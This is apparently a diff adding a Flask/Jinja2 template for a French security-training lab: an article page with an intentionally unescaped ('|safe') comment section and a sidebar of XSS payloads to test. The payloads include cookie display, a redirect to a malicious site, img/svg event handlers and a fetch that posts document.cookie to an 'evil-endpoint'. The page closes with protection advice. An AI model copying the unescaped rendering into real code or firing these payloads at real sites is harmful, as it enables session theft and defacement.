@@ -1,0 +1,109 @@
+{% extends "base.html" %}
+
+{% block title %}{{ article[1] }} - TP Sécurité{% endblock %}
+
+{% block content %}
+<div class="row">
+    <div class="col-md-8">
+        <article class="mb-4">
+            <h1>{{ article[1] }}</h1>
+            <p class="text-muted">Par {{ article[3] }}</p>
+            <div class="content">
+                {{ article[2]|safe }}
+            </div>
+        </article>
+        
+        <hr>
+        
+        <h3>💬 Commentaires ({{ comments|length }})</h3>
+        
+        {% if session.username %}
+        <div class="vulnerability-warning mb-4">
+            <h5>⚠️ Section Vulnérable XSS</h5>
+            <p>Les commentaires ci-dessous ne sont PAS protégés contre les injections XSS. 
+               Tout script injecté sera exécuté dans le navigateur des visiteurs.</p>
+        </div>
+        
+        <form action="{{ url_for('add_comment', article_id=article[0]) }}" method="POST" class="mb-4">
+            <div class="mb-3">
+                <label for="author" class="form-label">Nom (peut être différent de votre username)</label>
+                <input type="text" class="form-control" id="author" name="author" value="{{ session.username }}" required>
+            </div>
+            <div class="mb-3">
+                <label for="content" class="form-label">Commentaire</label>
+                <textarea class="form-control" id="content" name="content" rows="3" required></textarea>
+            </div>
+            <button type="submit" class="btn btn-primary">Ajouter un commentaire</button>
+        </form>
+        {% else %}
+        <p><a href="{{ url_for('login') }}">Connectez-vous</a> pour ajouter un commentaire.</p>
+        {% endif %}
+        
+        {% if comments %}
+            {% for comment in comments %}
+            <div class="card mb-3">
+                <div class="card-body">
+                    <h6 class="card-subtitle mb-2 text-muted">
+                        {{ comment[2] }} - {{ comment[4] }}
+                    </h6>
+                    <!-- VULNÉRABILITÉ XSS : Le contenu n'est pas échappé -->
+                    <p class="card-text">{{ comment[3]|safe }}</p>
+                </div>
+            </div>
+            {% endfor %}
+        {% else %}
+            <p>Aucun commentaire pour le moment.</p>
+        {% endif %}
+    </div>
+    
+    <div class="col-md-4">
+        <div class="attack-demo">
+            <h5>🎯 Exemples d'Attaques XSS à tester</h5>
+            
+            <h6>Scripts basiques :</h6>
+            <code>&lt;script&gt;alert('XSS Réussi!')&lt;/script&gt;</code><br><br>
+            
+            <h6>Vol de cookies :</h6>
+            <code>&lt;script&gt;alert(document.cookie)&lt;/script&gt;</code><br><br>
+            
+            <h6>Redirection malveillante :</h6>
+            <code>&lt;script&gt;window.location='https://malicious-site.com'&lt;/script&gt;</code><br><br>
+            
+            <h6>Image avec événement :</h6>
+            <code>&lt;img src="x" onerror="alert('XSS via img')"&gt;</code><br><br>
+            
+            <h6>SVG avec script :</h6>
+            <code>&lt;svg onload="alert('XSS via SVG')"&gt;</code><br><br>
+            
+            <h6>Simulation de vol de session :</h6>
+            <code>&lt;script&gt;
+fetch('/evil-endpoint', {
+  method: 'POST',
+  body: document.cookie
+});
+&lt;/script&gt;</code>
+        </div>
+        
+        <div class="attack-demo mt-3">
+            <h5>📝 Observation des Attaques</h5>
+            <p>Après avoir testé les exemples ci-dessus :</p>
+            <ol>
+                <li>Observez l'exécution du JavaScript</li>
+                <li>Vérifiez les logs dans la section Admin</li>
+                <li>Notez les patterns détectés automatiquement</li>
+                <li>Testez avec d'autres utilisateurs connectés</li>
+            </ol>
+        </div>
+        
+        <div class="vulnerability-warning mt-3">
+            <h5>🛡️ Comment se protéger :</h5>
+            <ul>
+                <li>Échapper tous les inputs utilisateur</li>
+                <li>Utiliser Content Security Policy (CSP)</li>
+                <li>Valider côté serveur ET client</li>
+                <li>Utiliser HTTPOnly pour les cookies</li>
+            </ul>
+        </div>
+    </div>
+</div>
+{% endblock %}
